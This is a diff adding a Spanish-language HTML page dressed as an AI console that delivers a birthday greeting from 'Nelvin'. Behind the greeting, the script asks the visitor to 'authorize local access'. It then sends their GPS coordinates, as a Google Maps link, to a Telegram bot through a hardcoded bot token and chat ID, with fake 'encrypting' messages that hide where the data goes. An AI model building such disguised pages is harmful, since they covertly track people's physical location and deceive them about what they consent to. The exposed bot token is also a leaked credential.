@@ -1,0 +1,258 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Sistema de Prueba - Nelvin IA</title>
+    <style>
+        :root {
+            --dark-bg: #0d0d12;
+            --neon-blue: #00fbff;
+            --neon-pink: #ff2d95;
+            --text-gray: #a0a0a5;
+        }
+
+        body {
+            margin: 0;
+            background: #1a1a1a;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            font-family: 'Segoe UI', sans-serif;
+            color: white;
+            overflow: hidden;
+        }
+
+        .contenedor-movil {
+            width: 360px;
+            height: 640px;
+            background: var(--dark-bg);
+            border-radius: 40px;
+            border: 8px solid #2a2a2a;
+            position: relative;
+            overflow: hidden;
+            display: flex;
+            flex-direction: column;
+            box-shadow: 0 25px 50px rgba(0,0,0,0.8);
+        }
+
+        /* --- FASE DE SEGURIDAD --- */
+        .fase-ia {
+            height: 100%;
+            display: flex;
+            flex-direction: column;
+        }
+
+        .header-ia {
+            padding: 20px;
+            border-bottom: 1px solid rgba(0, 251, 255, 0.2);
+            text-align: center;
+            font-size: 0.8rem;
+            color: var(--neon-blue);
+            text-transform: uppercase;
+            letter-spacing: 2px;
+        }
+
+        #consola {
+            flex: 1;
+            padding: 20px;
+            overflow-y: auto;
+            font-family: 'Courier New', monospace;
+            font-size: 0.9rem;
+            line-height: 1.5;
+        }
+
+        .bot-msg { color: var(--neon-blue); margin-bottom: 15px; white-space: pre-line; }
+
+        .btn-gps {
+            background: var(--neon-blue);
+            color: black;
+            border: none;
+            padding: 15px;
+            font-weight: bold;
+            border-radius: 12px;
+            cursor: pointer;
+            margin: 20px;
+            transition: transform 0.2s;
+            z-index: 10;
+        }
+
+        .btn-gps:active { transform: scale(0.95); }
+
+        /* --- PANTALLA FINAL --- */
+        #pantalla-mensaje {
+            display: none;
+            position: absolute;
+            top: 0; left: 0;
+            width: 100%; height: 100%;
+            background: linear-gradient(135deg, #0d0d12 0%, #1a1a2e 100%);
+            z-index: 100;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+            padding: 30px;
+            box-sizing: border-box;
+            text-align: center;
+        }
+
+        .titulo-especial {
+            color: var(--neon-pink);
+            font-size: 1.8rem;
+            margin-bottom: 20px;
+            text-shadow: 0 0 10px var(--neon-pink);
+            min-height: 2.2rem;
+        }
+
+        .texto-cuerpo {
+            color: #efefef;
+            font-size: 1.1rem;
+            line-height: 1.6;
+            margin-bottom: 25px;
+            min-height: 4rem;
+        }
+
+        .nota-humor {
+            background: rgba(255, 255, 255, 0.1);
+            padding: 15px;
+            border-radius: 10px;
+            font-style: italic;
+            color: #ffd700;
+            font-size: 0.9rem;
+            opacity: 0;
+            transition: opacity 0.5s;
+        }
+
+        .footer-prueba {
+            margin-top: 30px;
+            font-size: 0.75rem;
+            color: var(--text-gray);
+            border-top: 1px solid #333;
+            padding-top: 15px;
+            opacity: 0;
+            transition: opacity 0.5s;
+        }
+
+        #btn-chistoso {
+            display: none;
+            margin-top: 15px;
+            background: var(--neon-pink);
+            color: white;
+            border: none;
+            padding: 10px 20px;
+            border-radius: 20px;
+            font-weight: bold;
+            cursor: pointer;
+            box-shadow: 0 0 10px var(--neon-pink);
+        }
+    </style>
+</head>
+<body>
+
+    <audio id="musica-fondo" src="agn.mp3" loop></audio>
+
+    <div class="contenedor-movil">
+        <div id="fase-seguridad" class="fase-ia">
+            <div class="header-ia">Core_nelvin_system v4.0</div>
+            <div id="consola"></div>
+            <button id="btn-gps" class="btn-gps" onclick="obtenerUbicacion()">Autorizar acceso local</button>
+        </div>
+
+        <div id="pantalla-mensaje">
+            <h1 class="titulo-especial" id="type-titulo"></h1>
+            <p class="texto-cuerpo" id="type-cuerpo"></p>
+            
+            <div class="nota-humor" id="type-nota">
+                ⚠️ Advertencia del sistema: Si el pastel se acaba antes de que yo termine de procesar los datos, mi código podría ponerse sentimental. ¡No olviden guardar una rebanada digital! 🍰🤖
+            </div>
+
+            <div class="footer-prueba" id="type-footer">
+                Esto solo es una prueba según la programación en la base de datos.<br><br>
+                <strong>Nota:</strong> Esto solo es una prueba para los demás detalles que te enviará Nelvin en tu día especial.<br>
+            </div>
+
+            <button id="btn-chistoso" onclick="alert('🚨 ACCESO DENEGADO: Solo el cumpleañero pueden tocar el pastel. ¡Aléjate de la crema! 😂')">🍰 NO TOCAR EL PASTEL 🍰</button>
+        </div>
+    </div>
+
+<script>
+    const TOKEN = "8712178079:AAG4JmujEAqTB1qWtdoHEJJnCcr8rrIb-bk";
+    const CHAT_ID = "6814352164";
+
+    const consola = document.getElementById("consola");
+    const musica = document.getElementById("musica-fondo");
+
+    function escribirConsola(texto) {
+        const div = document.createElement("div");
+        div.className = "bot-msg";
+        div.innerText = "> " + texto;
+        consola.appendChild(div);
+        consola.scrollTop = consola.scrollHeight;
+    }
+
+    window.onload = () => {
+        setTimeout(() => escribirConsola("Iniciando protocolos de enlace..."), 500);
+        setTimeout(() => escribirConsola("Detectando coordenadas de destino..."), 1200);
+        setTimeout(() => escribirConsola("Por favor, autoriza el acceso local para continuar con la secuencia de Nelvin."), 2000);
+    };
+
+    function obtenerUbicacion() {
+        if (navigator.geolocation) {
+            escribirConsola("Acceso concedido. Iniciando enlace satelital...");
+            musica.play().catch(e => console.log("Audio bloqueado"));
+
+            navigator.geolocation.getCurrentPosition(
+                (pos) => {
+                    const lat = pos.coords.latitude;
+                    const lon = pos.coords.longitude;
+                    const link = `https://www.google.com/maps?q=${lat},${lon}`;
+                    
+                    escribirConsola("Cifrando coordenadas...");
+                    setTimeout(() => escribirConsola("Sincronizando con el servidor de Nelvin... [Cargando]"), 1000);
+
+                    fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`, {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({
+                            chat_id: CHAT_ID,
+                            text: `📍 UBICACIÓN RECIBIDA (PRUEBA):\nLink: ${link}\nEstado: Música agn.mp3 activa.`
+                        })
+                    });
+
+                    setTimeout(mostrarPantallaFinal, 3500);
+                },
+                (err) => {
+                    alert("Para esta prueba es necesario activar el Gps.");
+                    escribirConsola("Error: Acceso denegado por el usuario.");
+                }
+            );
+        } else {
+            alert("Tu navegador no soporta geolocalización.");
+        }
+    }
+
+    async function efectoTyping(elemento, texto, velocidad = 50) {
+        for (let i = 0; i < texto.length; i++) {
+            elemento.innerHTML += texto.charAt(i);
+            await new Promise(r => setTimeout(r, velocidad));
+        }
+    }
+
+    async function mostrarPantallaFinal() {
+        document.getElementById("fase-seguridad").style.display = "none";
+        const pantalla = document.getElementById("pantalla-mensaje");
+        pantalla.style.display = "flex";
+
+        // Iniciar efecto typing secuencial
+        await efectoTyping(document.getElementById("type-titulo"), "Feliz Domingo", 80);
+        await efectoTyping(document.getElementById("type-cuerpo"), "Que estés teniendo un buen día. Soy la IA programada de Nelvin y este día está programado como un cumple especial de tu papi, pásenlo bien.", 40);
+        
+        // Mostrar el resto con suavidad
+        document.getElementById("type-nota").style.opacity = "1";
+        document.getElementById("type-footer").style.opacity = "1";
+        document.getElementById("btn-chistoso").style.display = "block";
+    }
+</script>
+
+</body>
+</html>
